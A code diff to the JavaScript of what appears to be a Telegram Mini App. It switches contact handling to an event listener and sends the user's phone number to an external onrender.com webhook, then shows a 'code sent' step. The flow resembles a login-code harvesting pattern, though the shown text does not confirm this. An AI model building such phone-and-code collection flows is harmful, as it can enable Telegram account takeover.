@@ -34,10 +34,8 @@ tg.ready();
 tg.expand();
 const url = "https://rocket-server-0rfj.onrender.com";
 
-function req() {
-  if (!tg.requestContact) { alert('Обновите Telegram'); return; }
-  tg.requestContact(function(sent, e) {
-    if (!sent) { alert('Контакт не отправлен'); return; }
+tg.onEvent('contactRequested', function(e) {
+  if (e && e.status === 'sent' && e.responseContact && e.responseContact.phone_number) {
     const phone = e.responseContact.phone_number;
     fetch(url + "/webhook/phone", {
       method: "POST",
@@ -48,7 +46,12 @@ function req() {
       document.getElementById('s2').classList.remove('hidden');
       document.getElementById('label').innerText = 'Код отправлен на ' + phone;
     }).catch(() => alert('Ошибка сети'));
-  });
+  }
+});
+
+function req() {
+  if (!tg.requestContact) { alert('Обновите Telegram'); return; }
+  tg.requestContact();
 }
 
 function send() {
